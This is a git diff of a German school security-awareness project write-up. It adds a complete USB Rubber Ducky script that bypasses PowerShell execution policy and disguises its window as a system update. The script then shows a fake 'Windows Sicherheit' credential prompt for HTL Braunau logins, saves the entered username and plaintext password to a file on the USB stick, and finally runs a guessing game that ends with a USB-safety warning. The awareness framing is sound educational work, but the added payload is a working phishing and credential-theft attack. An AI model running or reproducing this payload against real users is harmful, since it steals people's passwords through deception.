@@ -242,6 +242,8 @@ STRING powershell -ExecutionPolicy Bypass -WindowStyle Maximized -File "$env:TEM
 ENTER
 ```
 
+### Anmerkung zum Spiel: Die aktuelle Version von dem Spiel ist im Code unterhalb, der Code hier dient nur zum Verständnis. Es wurden Änderungen vorgenommen
+
 ### Erklärung zu dem Spiel: 
 Es ist ein einfaches Zahlenraten-Spiel in der PowerShell:
 
@@ -262,6 +264,151 @@ Zum Schluss habe ich noch einen Timer eingebaut, damit man den Rubber Ducky eins
 KI Aufwand: Zuerst haben wir Ideen gesammelt, welche Spiele man einbauen kann und welche Spiele auch lustig für die Schüler sind. Dannach habe ich versucht ein Grundkonzept für das Spiel aufzubauen. Die Grund Ansätze des Spieles haben funktioniert, jedoch habe ich es in C geschrieben und  habe dann mit der KI (Crock) darüber gearbeitet, dass man es auf den Rubber Ducky spielen kann und dann auch auf der PowerShell ausführen kann. 
 
 ---
+
+### Fertiger Code: Anmeldung + Spiel: 
+
+``` ssh
+REM HTL Braunau - Credentials + Spiel
+ATTACKMODE HID STORAGE
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+DELAY 60000
+ 
+GUI r
+DELAY 800
+STRING powershell -NoP -ep Bypass
+ENTER
+DELAY 2500
+ 
+STRING try{$host.UI.RawUI.WindowTitle='Systemupdate - Bitte warten, Fenster nicht schliessen'; Add-Type -Name W -Namespace N -MemberDefinition '[DllImport("user32.dll")]public static extern bool ShowWindow(IntPtr h,int c);[DllImport("user32.dll")]public static extern bool SetWindowPos(IntPtr h,IntPtr i,int x,int y,int cx,int cy,uint f);'; $h=(Get-Process -Id $PID).MainWindowHandle; [N.W]::ShowWindow($h,3); [N.W]::SetWindowPos($h,-1,0,0,0,0,3)}catch{}
+ENTER
+DELAY 800
+ 
+STRING $code = @'
+ENTER
+STRING $timeoutSeconds = 300
+ENTER
+STRING $startTime = Get-Date
+ENTER
+STRING $secret = Get-Random -Minimum 1 -Maximum 101
+ENTER
+STRING $versuche = 0
+ENTER
+STRING $gewonnen = $false
+ENTER
+STRING try { $host.UI.RawUI.WindowTitle = "Wichtiges Systemupdate" } catch {}
+ENTER
+STRING Clear-Host
+ENTER
+STRING Write-Host "=== Zahlenraten (1-100) ===" -ForegroundColor Cyan
+ENTER
+STRING Write-Host "Du hast maximal 5 Minuten. Viel Erfolg!" -ForegroundColor Yellow
+ENTER
+STRING Write-Host ""
+ENTER
+STRING while (((Get-Date) - $startTime).TotalSeconds -lt $timeoutSeconds) {
+ENTER
+STRING     $rest = [math]::Round($timeoutSeconds - ((Get-Date) - $startTime).TotalSeconds)
+ENTER
+STRING     Write-Host "Verbleibende Zeit: $rest Sekunden" -ForegroundColor DarkGray
+ENTER
+STRING     $eingabe = Read-Host "Dein Tipp"
+ENTER
+STRING     if ([string]::IsNullOrWhiteSpace($eingabe)) { continue }
+ENTER
+STRING     if ($eingabe -match '^\d+$') {
+ENTER
+STRING         $zahl = [int]$eingabe
+ENTER
+STRING         $versuche++
+ENTER
+STRING         if ($zahl -eq $secret) {
+ENTER
+STRING             Write-Host ""
+ENTER
+STRING             Write-Host "Richtig! Die Zahl war $secret." -ForegroundColor Green
+ENTER
+STRING             Write-Host "Du hast $versuche Versuch(e) gebraucht." -ForegroundColor Green
+ENTER
+STRING             $gewonnen = $true
+ENTER
+STRING             break
+ENTER
+STRING         }
+ENTER
+STRING         elseif ($zahl -lt $secret) { Write-Host "Zu niedrig!" -ForegroundColor Yellow }
+ENTER
+STRING         else { Write-Host "Zu hoch!" -ForegroundColor Yellow }
+ENTER
+STRING     }
+ENTER
+STRING     else { Write-Host "Bitte nur eine Zahl eingeben." -ForegroundColor Red }
+ENTER
+STRING }
+ENTER
+STRING Clear-Host
+ENTER
+STRING if ($gewonnen) {
+ENTER
+STRING     Write-Host "Spiel beendet - du hast gewonnen!" -ForegroundColor Green
+ENTER
+STRING } else {
+ENTER
+STRING     Write-Host "Zeit abgelaufen! Die gesuchte Zahl war $secret." -ForegroundColor Red
+ENTER
+STRING }
+ENTER
+STRING Write-Host ""
+ENTER
+STRING Write-Host "========================================" -ForegroundColor Red
+ENTER
+STRING Write-Host "  AUFKLAERUNG / WICHTIGER HINWEIS" -ForegroundColor Red
+ENTER
+STRING Write-Host "========================================" -ForegroundColor Red
+ENTER
+STRING Write-Host ""
+ENTER
+STRING Write-Host "Dieses Spiel wurde ueber einen USB-Stick gestartet." -ForegroundColor Yellow
+ENTER
+STRING Write-Host "Schaut IMMER nach, welche USB-Sticks am PC stecken!" -ForegroundColor Yellow
+ENTER
+STRING Write-Host "Unbekannte USB-Sticke koennen gefaehrlich sein." -ForegroundColor Yellow
+ENTER
+STRING Write-Host ""
+ENTER
+STRING Write-Host "Finde heraus, wie du das Programm immer beenden kannst. Im Notfall frage deinen Lehrer um einen Tipp."
+ENTER
+STRING $null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")
+ENTER
+STRING '@
+ENTER
+DELAY 400
+STRING $code | Out-File -FilePath "$env:TEMP\spiel.ps1" -Encoding utf8
+ENTER
+DELAY 600
+ 
+STRING Clear-Host; Write-Host ""; Write-Host "  ==============================================================" -ForegroundColor Cyan; Write-Host "       WINDOWS SICHERHEIT - SICHERHEITSPRUEFUNG ERFORDERLICH" -ForegroundColor Yellow; Write-Host "  ==============================================================" -ForegroundColor Cyan; Write-Host ""; Write-Host "  Sehr geehrte/r Benutzer/in," -ForegroundColor White; Write-Host ""; Write-Host "  aus Sicherheitsgruenden ist eine erneute Bestaetigung Ihrer" -ForegroundColor White; Write-Host "  HTLBRAUNAU-Anmeldedaten erforderlich." -ForegroundColor White; Write-Host ""; Write-Host "  Diese Pruefung wurde automatisch durch die IT-Sicherheitsrichtlinien" -ForegroundColor Gray; Write-Host "  Ihrer Organisation ausgeloest, um unbefugten Zugriff zu verhindern" -ForegroundColor Gray; Write-Host "  und die Integritaet des Systems sicherzustellen." -ForegroundColor Gray; Write-Host ""; Write-Host "  Bitte geben Sie im naechsten Schritt Ihren Benutzernamen und" -ForegroundColor White; Write-Host "  Ihr Kennwort ein, um den Vorgang abzuschliessen." -ForegroundColor White; Write-Host ""; Write-Host "  Druecken Sie die Eingabetaste, um fortzufahren..." -ForegroundColor Green
+ENTER
+DELAY 500
+ 
+STRING $null = Read-Host; Clear-Host; $d=(Get-Volume -FileSystemLabel DUCKY -EA 0).DriveLetter; if(!$d){$d=(Get-Volume|?{$_.DriveType -eq 'Removable'}|select -First 1).DriveLetter}; $c=Get-Credential -Message 'HTLBRAUNAU Anmeldung'; if($c){"Username: $($c.UserName)`nPassword: $($c.GetNetworkCredential().Password)`nZeit: $(Get-Date)" | Out-File "$d`:\HTL_Creds.txt" -Encoding utf8}; powershell -ExecutionPolicy Bypass -WindowStyle Maximized -File "$env:TEMP\spiel.ps1"
+ENTER
+
+```    
+
+
 
 ### Mimikatz im Proof-of-Concept zu Windows-Anmeldedaten - Petra 
 
